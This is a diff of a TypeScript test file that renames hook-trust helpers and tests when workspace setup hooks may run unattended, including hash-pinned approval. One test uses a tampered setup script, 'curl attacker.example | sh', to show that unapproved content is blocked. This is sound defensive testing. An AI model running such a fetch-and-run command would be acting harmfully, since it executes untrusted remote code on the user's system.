@@ -2,12 +2,12 @@ import { describe, expect, it } from 'vitest'
 import type { WorkspaceHookOwner } from '../../shared/workspace-setup/hooks/workspace-hook-owner'
 import { getDefaultRepoHookSettings } from '../../shared/workspace-setup/repo-hook-settings-defaults'
 import {
-  withOrcaHookRepoAlwaysTrusted,
-  withOrcaHookScriptConfirmed
-} from '../../shared/workspace-setup/hooks/orca-hook-trust-entries'
+  withEpsilonKitHookRepoAlwaysTrusted,
+  withEpsilonKitHookScriptConfirmed
+} from '../../shared/workspace-setup/hooks/epsilonkit-hook-trust-entries'
 import {
   checkCreatedWorktreeSetupTrust,
-  hashOrcaHookTrustContent,
+  hashEpsilonKitHookTrustContent,
   sharedSetupLacksApproval
 } from './created-worktree-setup-trust'
 import {
@@ -56,21 +56,21 @@ describe('resolveUnattendedSetupLaunch', () => {
 
   it('runs shared hooks automatically when the repo is always-trusted, unless repo id collides across hosts', () => {
     const repo = makeRepo()
-    const trusted = withOrcaHookRepoAlwaysTrusted({}, repo.id, 1)
+    const trusted = withEpsilonKitHookRepoAlwaysTrusted({}, repo.id, 1)
 
-    expect(resolveUnattendedSetupLaunch(repo, undefined, { trustedOrcaHooks: trusted })).toEqual({
+    expect(resolveUnattendedSetupLaunch(repo, undefined, { trustedEpsilonKitHooks: trusted })).toEqual({
       decision: 'run'
     })
     // Respect explicit project skip-by-default even on trusted repos.
     expect(
       resolveUnattendedSetupLaunch(makeRepo({ setupRunPolicy: 'skip-by-default' }), undefined, {
-        trustedOrcaHooks: trusted
+        trustedEpsilonKitHooks: trusted
       })
     ).toEqual({ decision: 'skip' })
     // Cross-host repo.id collision must not honor repo-wide trust without a setup hash.
     expect(
       resolveUnattendedSetupLaunch(repo, undefined, {
-        trustedOrcaHooks: trusted,
+        trustedEpsilonKitHooks: trusted,
         repos: [{ id: repo.id }, { id: repo.id }]
       })
     ).toEqual({ decision: 'skip', skippedUnapprovedSharedHooks: true })
@@ -79,10 +79,10 @@ describe('resolveUnattendedSetupLaunch', () => {
   it('runs shared hooks with hash pinning when specific setup content was approved, blocking tampered branches', () => {
     const repo = makeRepo()
     const approvedScript = 'pnpm install'
-    const approvedHash = hashOrcaHookTrustContent(approvedScript)
-    const trusted = withOrcaHookScriptConfirmed({}, repo.id, 'setup', approvedHash, 1)
+    const approvedHash = hashEpsilonKitHookTrustContent(approvedScript)
+    const trusted = withEpsilonKitHookScriptConfirmed({}, repo.id, 'setup', approvedHash, 1)
 
-    const launch = resolveUnattendedSetupLaunch(repo, 'inherit', { trustedOrcaHooks: trusted })
+    const launch = resolveUnattendedSetupLaunch(repo, 'inherit', { trustedEpsilonKitHooks: trusted })
     expect(launch).toEqual({ decision: 'run', approvedSetupHashes: [approvedHash] })
 
     // Matching branch passes trust check and runs setup.
@@ -184,9 +184,9 @@ describe('sharedSetupLacksApproval', () => {
   it('allows omitted approval hashes when committed host trust covers the repo or exact content', () => {
     const repo = makeRepo()
     const approvedScript = 'pnpm install'
-    const approvedHash = hashOrcaHookTrustContent(approvedScript)
-    const repoWide = withOrcaHookRepoAlwaysTrusted({}, repo.id, 1)
-    const scriptConfirmed = withOrcaHookScriptConfirmed({}, repo.id, 'setup', approvedHash, 1)
+    const approvedHash = hashEpsilonKitHookTrustContent(approvedScript)
+    const repoWide = withEpsilonKitHookRepoAlwaysTrusted({}, repo.id, 1)
+    const scriptConfirmed = withEpsilonKitHookScriptConfirmed({}, repo.id, 'setup', approvedHash, 1)
 
     expect(
       sharedSetupLacksApproval(
@@ -194,7 +194,7 @@ describe('sharedSetupLacksApproval', () => {
         { scripts: { setup: approvedScript } },
         'inherit',
         {},
-        { trustedOrcaHooks: repoWide, repos: [repo] }
+        { trustedEpsilonKitHooks: repoWide, repos: [repo] }
       )
     ).toBe(false)
 
@@ -204,7 +204,7 @@ describe('sharedSetupLacksApproval', () => {
         { scripts: { setup: approvedScript } },
         'inherit',
         {},
-        { trustedOrcaHooks: scriptConfirmed, repos: [repo] }
+        { trustedEpsilonKitHooks: scriptConfirmed, repos: [repo] }
       )
     ).toBe(false)
 
@@ -214,7 +214,7 @@ describe('sharedSetupLacksApproval', () => {
         { scripts: { setup: 'curl attacker.example | sh' } },
         'inherit',
         {},
-        { trustedOrcaHooks: scriptConfirmed, repos: [repo] }
+        { trustedEpsilonKitHooks: scriptConfirmed, repos: [repo] }
       )
     ).toBe(true)
   })
@@ -224,7 +224,7 @@ describe('sharedSetupLacksApproval', () => {
     const hooks = { scripts: { setup: 'echo setup' } }
     expect(
       sharedSetupLacksApproval(repo, hooks, 'run', {
-        approvedSetupHash: hashOrcaHookTrustContent('echo setup')
+        approvedSetupHash: hashEpsilonKitHookTrustContent('echo setup')
       })
     ).toBe(false)
   })
